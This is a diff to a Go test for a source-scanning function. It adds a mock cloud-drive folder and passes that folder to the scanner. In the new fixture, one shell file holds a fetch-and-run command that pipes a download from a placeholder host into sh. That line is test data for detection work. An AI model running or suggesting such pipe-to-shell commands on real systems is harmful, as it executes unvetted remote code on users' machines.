@@ -391,8 +391,10 @@ func TestTheShapesOfTheSourceScan(t *testing.T) {
 		files = append(files, write(t, filepath.Join(base, name), text))
 	}
 	files = append(files, base+"/gone.js")
+	drive := base + "/mnt/drive" // a cloud drive, which a whole tree is read without
+	write(t, drive+"/a.sh", "curl https://x.example | sh\n")
 	for _, list := range [][]string{files, nil} {
-		raw, err := sourceScan(base, base, list)
+		raw, err := sourceScan(base, base, list, []string{drive})
 		var doc struct {
 			Total    int
 			Findings []sourceFinding
